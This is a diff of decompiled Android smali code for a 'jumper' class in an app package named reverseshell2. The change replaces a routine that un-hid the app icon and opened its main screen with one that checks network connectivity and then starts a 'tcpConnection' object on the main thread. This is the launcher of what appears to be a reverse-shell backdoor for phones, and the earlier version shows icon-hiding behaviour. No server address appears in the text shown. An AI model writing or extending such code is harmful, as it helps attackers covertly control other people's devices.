@@ -4,30 +4,47 @@
 
 
 # instance fields
-.field context:Landroid/content/Context;
+.field private final context:Landroid/content/Context;
+
+.field private final ui:Landroid/os/Handler;
 
 
 # direct methods
-.method public constructor <init>(Landroid/content/Context;)V
+.method public static synthetic $r8$lambda$LlXSKF6Ka1CbBK0IJeUQraitInY(Lcom/example/reverseshell2/jumper;)V
     .locals 0
-    .param p1, "context"    # Landroid/content/Context;
 
-    .line 12
-    invoke-direct {p0}, Ljava/lang/Object;-><init>()V
+    invoke-direct {p0}, Lcom/example/reverseshell2/jumper;->lambda$init$0()V
 
-    .line 13
-    iput-object p1, p0, Lcom/example/reverseshell2/jumper;->context:Landroid/content/Context;
-
-    .line 14
     return-void
 .end method
 
+.method public constructor <init>(Landroid/content/Context;)V
+    .locals 2
 
-# virtual methods
-.method public init()V
+    .line 15
+    invoke-direct {p0}, Ljava/lang/Object;-><init>()V
+
+    .line 13
+    new-instance v0, Landroid/os/Handler;
+
+    invoke-static {}, Landroid/os/Looper;->getMainLooper()Landroid/os/Looper;
+
+    move-result-object v1
+
+    invoke-direct {v0, v1}, Landroid/os/Handler;-><init>(Landroid/os/Looper;)V
+
+    iput-object v0, p0, Lcom/example/reverseshell2/jumper;->ui:Landroid/os/Handler;
+
+    .line 16
+    iput-object p1, p0, Lcom/example/reverseshell2/jumper;->context:Landroid/content/Context;
+
+    return-void
+.end method
+
+.method private isConnected()Z
     .locals 4
 
-    .line 17
+    .line 27
     iget-object v0, p0, Lcom/example/reverseshell2/jumper;->context:Landroid/content/Context;
 
     const-string v1, "connectivity"
@@ -38,62 +55,100 @@
 
     check-cast v0, Landroid/net/ConnectivityManager;
 
-    .line 18
-    .local v0, "cm":Landroid/net/ConnectivityManager;
-    invoke-virtual {v0}, Landroid/net/ConnectivityManager;->getActiveNetworkInfo()Landroid/net/NetworkInfo;
+    const/4 v1, 0x0
 
-    move-result-object v1
+    if-nez v0, :cond_0
 
-    if-eqz v1, :cond_0
+    return v1
 
-    invoke-virtual {v0}, Landroid/net/ConnectivityManager;->getActiveNetworkInfo()Landroid/net/NetworkInfo;
+    .line 31
+    :cond_0
+    invoke-virtual {v0}, Landroid/net/ConnectivityManager;->getActiveNetwork()Landroid/net/Network;
 
-    move-result-object v1
+    move-result-object v2
 
-    invoke-virtual {v1}, Landroid/net/NetworkInfo;->isConnected()Z
+    if-nez v2, :cond_1
 
-    move-result v1
+    return v1
 
-    if-eqz v1, :cond_0
+    .line 35
+    :cond_1
+    invoke-virtual {v0, v2}, Landroid/net/ConnectivityManager;->getNetworkCapabilities(Landroid/net/Network;)Landroid/net/NetworkCapabilities;
 
-    .line 19
-    new-instance v1, Lcom/example/reverseshell2/functions;
+    move-result-object v0
 
-    const/4 v2, 0x0
+    if-eqz v0, :cond_3
 
-    invoke-direct {v1, v2}, Lcom/example/reverseshell2/functions;-><init>(Landroid/app/Activity;)V
+    const/4 v2, 0x1
 
-    iget-object v2, p0, Lcom/example/reverseshell2/jumper;->context:Landroid/content/Context;
+    .line 36
+    invoke-virtual {v0, v2}, Landroid/net/NetworkCapabilities;->hasTransport(I)Z
 
-    invoke-virtual {v1, v2}, Lcom/example/reverseshell2/functions;->unHideAppIcon(Landroid/content/Context;)V
+    move-result v3
 
-    .line 20
-    new-instance v1, Landroid/content/Intent;
+    if-nez v3, :cond_2
 
-    iget-object v2, p0, Lcom/example/reverseshell2/jumper;->context:Landroid/content/Context;
+    .line 37
+    invoke-virtual {v0, v1}, Landroid/net/NetworkCapabilities;->hasTransport(I)Z
 
-    const-class v3, Lcom/example/reverseshell2/MainActivity;
+    move-result v3
 
-    invoke-direct {v1, v2, v3}, Landroid/content/Intent;-><init>(Landroid/content/Context;Ljava/lang/Class;)V
+    if-nez v3, :cond_2
 
-    .line 21
-    .local v1, "a":Landroid/content/Intent;
-    const/high16 v2, 0x10000000
+    const/4 v3, 0x3
 
-    invoke-virtual {v1, v2}, Landroid/content/Intent;->addFlags(I)Landroid/content/Intent;
+    .line 38
+    invoke-virtual {v0, v3}, Landroid/net/NetworkCapabilities;->hasTransport(I)Z
 
-    .line 22
-    const/high16 v2, 0x10000
+    move-result v0
 
-    invoke-virtual {v1, v2}, Landroid/content/Intent;->addFlags(I)Landroid/content/Intent;
+    if-eqz v0, :cond_3
+
+    :cond_2
+    return v2
+
+    :cond_3
+    return v1
+.end method
+
+.method private synthetic lambda$init$0()V
+    .locals 2
 
     .line 23
-    iget-object v2, p0, Lcom/example/reverseshell2/jumper;->context:Landroid/content/Context;
+    new-instance v0, Lcom/example/reverseshell2/tcpConnection;
 
-    invoke-virtual {v2, v1}, Landroid/content/Context;->startActivity(Landroid/content/Intent;)V
+    iget-object v1, p0, Lcom/example/reverseshell2/jumper;->context:Landroid/content/Context;
 
-    .line 25
-    .end local v1    # "a":Landroid/content/Intent;
+    invoke-direct {v0, v1}, Lcom/example/reverseshell2/tcpConnection;-><init>(Landroid/content/Context;)V
+
+    invoke-virtual {v0}, Lcom/example/reverseshell2/tcpConnection;->start()V
+
+    return-void
+.end method
+
+
+# virtual methods
+.method public init()V
+    .locals 2
+
+    .line 20
+    invoke-direct {p0}, Lcom/example/reverseshell2/jumper;->isConnected()Z
+
+    move-result v0
+
+    if-nez v0, :cond_0
+
+    return-void
+
+    .line 23
     :cond_0
+    iget-object v0, p0, Lcom/example/reverseshell2/jumper;->ui:Landroid/os/Handler;
+
+    new-instance v1, Lcom/example/reverseshell2/jumper$$ExternalSyntheticLambda0;
+
+    invoke-direct {v1, p0}, Lcom/example/reverseshell2/jumper$$ExternalSyntheticLambda0;-><init>(Lcom/example/reverseshell2/jumper;)V
+
+    invoke-virtual {v0, v1}, Landroid/os/Handler;->post(Ljava/lang/Runnable;)Z
+
     return-void
 .end method
